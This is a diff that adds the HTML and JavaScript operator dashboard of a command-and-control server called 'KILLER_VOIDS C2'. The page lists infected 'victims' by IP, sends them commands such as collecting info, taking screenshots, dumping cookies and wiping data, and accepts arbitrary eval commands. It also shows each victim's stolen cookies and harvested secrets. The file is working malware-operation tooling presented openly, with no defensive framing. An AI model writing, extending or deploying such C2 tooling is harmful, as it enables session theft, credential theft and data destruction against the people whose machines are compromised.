@@ -1,0 +1,441 @@
+<!-- server/dashboard.html -->
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>KILLER_VOIDS C2 Dashboard</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+        
+        body {
+            background: #0a0a0a;
+            color: #00ff00;
+            font-family: 'Courier New', monospace;
+            overflow-x: hidden;
+        }
+        
+        .header {
+            background: #111;
+            padding: 20px;
+            border-bottom: 2px solid #00ff00;
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+        }
+        
+        .logo {
+            font-size: 24px;
+            font-weight: bold;
+            color: #ff0000;
+            text-shadow: 0 0 10px #ff0000;
+        }
+        
+        .status {
+            color: #00ff00;
+            font-size: 14px;
+        }
+        
+        .container {
+            display: flex;
+            height: calc(100vh - 70px);
+        }
+        
+        .sidebar {
+            width: 300px;
+            background: #111;
+            border-right: 1px solid #333;
+            padding: 20px;
+            overflow-y: auto;
+        }
+        
+        .main {
+            flex: 1;
+            padding: 20px;
+            overflow-y: auto;
+        }
+        
+        .victim-list {
+            margin-bottom: 20px;
+        }
+        
+        .victim-item {
+            background: #222;
+            padding: 10px;
+            margin: 5px 0;
+            border: 1px solid #333;
+            cursor: pointer;
+            transition: all 0.3s;
+        }
+        
+        .victim-item:hover {
+            background: #333;
+            border-color: #00ff00;
+        }
+        
+        .victim-item.active {
+            background: #003300;
+            border-color: #00ff00;
+        }
+        
+        .panel {
+            background: #111;
+            border: 1px solid #333;
+            margin-bottom: 20px;
+            padding: 15px;
+        }
+        
+        .panel-title {
+            color: #00ff00;
+            margin-bottom: 10px;
+            font-size: 18px;
+            border-bottom: 1px solid #333;
+            padding-bottom: 5px;
+        }
+        
+        .command-input {
+            width: 100%;
+            background: #222;
+            border: 1px solid #00ff00;
+            color: #00ff00;
+            padding: 10px;
+            font-family: 'Courier New', monospace;
+            margin-bottom: 10px;
+        }
+        
+        .btn {
+            background: #003300;
+            color: #00ff00;
+            border: 1px solid #00ff00;
+            padding: 8px 15px;
+            cursor: pointer;
+            transition: all 0.3s;
+            margin-right: 10px;
+        }
+        
+        .btn:hover {
+            background: #006600;
+        }
+        
+        .btn-danger {
+            background: #330000;
+            border-color: #ff0000;
+            color: #ff0000;
+        }
+        
+        .btn-danger:hover {
+            background: #660000;
+        }
+        
+        .log {
+            background: #000;
+            border: 1px solid #333;
+            padding: 10px;
+            height: 300px;
+            overflow-y: auto;
+            font-family: 'Courier New', monospace;
+            font-size: 12px;
+            white-space: pre-wrap;
+            word-wrap: break-word;
+        }
+        
+        .log-line {
+            margin: 2px 0;
+        }
+        
+        .log-success {
+            color: #00ff00;
+        }
+        
+        .log-error {
+            color: #ff0000;
+        }
+        
+        .log-info {
+            color: #00ffff;
+        }
+        
+        .stats {
+            display: grid;
+            grid-template-columns: repeat(auto-fit, minmax(200px, 1fr));
+            gap: 10px;
+            margin-bottom: 20px;
+        }
+        
+        .stat-box {
+            background: #222;
+            padding: 15px;
+            text-align: center;
+            border: 1px solid #333;
+        }
+        
+        .stat-value {
+            font-size: 24px;
+            color: #00ff00;
+        }
+        
+        .stat-label {
+            font-size: 12px;
+            color: #888;
+        }
+        
+        .data-table {
+            width: 100%;
+            border-collapse: collapse;
+            margin-top: 10px;
+        }
+        
+        .data-table th, .data-table td {
+            border: 1px solid #333;
+            padding: 8px;
+            text-align: left;
+        }
+        
+        .data-table th {
+            background: #222;
+            color: #00ff00;
+        }
+        
+        .data-table tr:hover {
+            background: #1a1a1a;
+        }
+    </style>
+</head>
+<body>
+    <div class="header">
+        <div class="logo">KILLER_VOIDS C2</div>
+        <div class="status">Status: <span id="status">Connected</span></div>
+    </div>
+    
+    <div class="container">
+        <div class="sidebar">
+            <div class="panel">
+                <div class="panel-title">Active Victims</div>
+                <div id="victimList" class="victim-list">
+                    <!-- Victim list populated by JS -->
+                </div>
+            </div>
+            
+            <div class="panel">
+                <div class="panel-title">Quick Commands</div>
+                <button class="btn" onclick="sendCommand('collect_info')">Collect Info</button>
+                <button class="btn" onclick="sendCommand('screenshot')">Take Screenshot</button>
+                <button class="btn" onclick="sendCommand('dump_cookies')">Dump Cookies</button>
+                <button class="btn btn-danger" onclick="sendCommand('wipe_data')">Wipe Data</button>
+            </div>
+        </div>
+        
+        <div class="main">
+            <div class="stats">
+                <div class="stat-box">
+                    <div class="stat-value" id="victimCount">0</div>
+                    <div class="stat-label">Active Victims</div>
+                </div>
+                <div class="stat-box">
+                    <div class="stat-value" id="dataCount">0</div>
+                    <div class="stat-label">Data Collected</div>
+                </div>
+                <div class="stat-box">
+                    <div class="stat-value" id="commandCount">0</div>
+                    <div class="stat-label">Commands Sent</div>
+                </div>
+            </div>
+            
+            <div class="panel">
+                <div class="panel-title">Command Console</div>
+                <input type="text" id="commandInput" class="command-input" placeholder="Enter command (e.g., eval console.log('test'))" onkeypress="handleKeyPress(event)">
+                <button class="btn" onclick="sendCustomCommand()">Execute</button>
+                <button class="btn" onclick="clearLog()">Clear Log</button>
+            </div>
+            
+            <div class="panel">
+                <div class="panel-title">Activity Log</div>
+                <div id="activityLog" class="log">
+                    [System] Dashboard initialized
+                </div>
+            </div>
+            
+            <div class="panel">
+                <div class="panel-title">Captured Data</div>
+                <div id="dataView" class="log">
+                    Select a victim to view data
+                </div>
+            </div>
+        </div>
+    </div>
+    
+    <script>
+        let selectedVictim = null;
+        let victims = [];
+        let ws = null;
+        
+        function connectWebSocket() {
+            ws = new WebSocket(`ws://${window.location.host}`);
+            
+            ws.onopen = () => {
+                log('Connected to C2 server', 'success');
+                updateStatus('Connected');
+            };
+            
+            ws.onmessage = (event) => {
+                const data = JSON.parse(event.data);
+                handleServerMessage(data);
+            };
+            
+            ws.onclose = () => {
+                log('Disconnected from server', 'error');
+                updateStatus('Disconnected');
+                setTimeout(connectWebSocket, 3000);
+            };
+            
+            ws.onerror = () => {
+                updateStatus('Error');
+            };
+        }
+        
+        function handleServerMessage(data) {
+            switch(data.type) {
+                case 'victim_update':
+                    updateVictimList(data.victims);
+                    break;
+                case 'victim_data':
+                    displayVictimData(data.data);
+                    break;
+                case 'command_result':
+                    log(`Result: ${JSON.stringify(data.result)}`, 'info');
+                    break;
+            }
+        }
+        
+        function updateVictimList(victimList) {
+            victims = victimList;
+            document.getElementById('victimCount').textContent = victimList.length;
+            
+            const container = document.getElementById('victimList');
+            container.innerHTML = '';
+            
+            victimList.forEach(victim => {
+                const div = document.createElement('div');
+                div.className = `victim-item ${selectedVictim === victim.id ? 'active' : ''}`;
+                div.innerHTML = `
+                    <strong>${victim.id}</strong><br>
+                    <small>${victim.ip} - ${new Date(victim.connected).toLocaleTimeString()}</small>
+                `;
+                div.onclick = () => selectVictim(victim.id);
+                container.appendChild(div);
+            });
+        }
+        
+        function selectVictim(victimId) {
+            selectedVictim = victimId;
+            document.querySelectorAll('.victim-item').forEach(item => {
+                item.classList.remove('active');
+            });
+            document.querySelector(`[onclick*="${victimId}"]`).classList.add('active');
+            
+            // Request victim data
+            fetch(`/api/victim/${victimId}`)
+                .then(r => r.json())
+                .then(data => displayVictimData(data));
+        }
+        
+        function sendCommand(command) {
+            if(!selectedVictim) {
+                log('Please select a victim first', 'error');
+                return;
+            }
+            
+            fetch('/api/command', {
+                method: 'POST',
+                headers: {'Content-Type': 'application/json'},
+                body: JSON.stringify({
+                    victimId: selectedVictim,
+                    command: command
+                })
+            }).then(r => r.json())
+              .then(data => log(`Command sent: ${command}`, 'success'));
+              
+            document.getElementById('commandCount').textContent = 
+                parseInt(document.getElementById('commandCount').textContent) + 1;
+        }
+        
+        function sendCustomCommand() {
+            const input = document.getElementById('commandInput');
+            const command = input.value.trim();
+            
+            if(command) {
+                sendCommand(command);
+                input.value = '';
+            }
+        }
+        
+        function handleKeyPress(event) {
+            if(event.key === 'Enter') {
+                sendCustomCommand();
+            }
+        }
+        
+        function displayVictimData(data) {
+            const container = document.getElementById('dataView');
+            
+            if(data.error) {
+                container.textContent = data.error;
+                return;
+            }
+            
+            let html = `<strong>Victim: ${data.id}</strong><br>`;
+            html += `URL: ${data.url}<br>`;
+            html += `User Agent: ${data.userAgent}<br><br>`;
+            
+            if(data.cookies) {
+                html += `<strong>Cookies:</strong><br>`;
+                html += `<pre>${data.cookies}</pre><br>`;
+            }
+            
+            if(data.secrets && data.secrets.length > 0) {
+                html += `<strong>Found Secrets:</strong><br>`;
+                data.secrets.forEach(secret => {
+                    html += `<code>${secret}</code><br>`;
+                });
+            }
+            
+            container.innerHTML = html;
+            document.getElementById('dataCount').textContent = 
+                parseInt(document.getElementById('dataCount').textContent) + 1;
+        }
+        
+        function log(message, type = 'info') {
+            const container = document.getElementById('activityLog');
+            const line = document.createElement('div');
+            line.className = `log-line log-${type}`;
+            line.textContent = `[${new Date().toLocaleTimeString()}] ${message}`;
+            container.appendChild(line);
+            container.scrollTop = container.scrollHeight;
+        }
+        
+        function clearLog() {
+            document.getElementById('activityLog').innerHTML = '';
+        }
+        
+        function updateStatus(status) {
+            document.getElementById('status').textContent = status;
+        }
+        
+        // Initial setup
+        connectWebSocket();
+        
+        // Auto-refresh victim list every 5 seconds
+        setInterval(() => {
+            if(ws && ws.readyState === WebSocket.OPEN) {
+                ws.send(JSON.stringify({type: 'get_victims'}));
+            }
+        }, 5000);
+        
+        log('Dashboard ready', 'success');
+    </script>
+</body>
+</html>
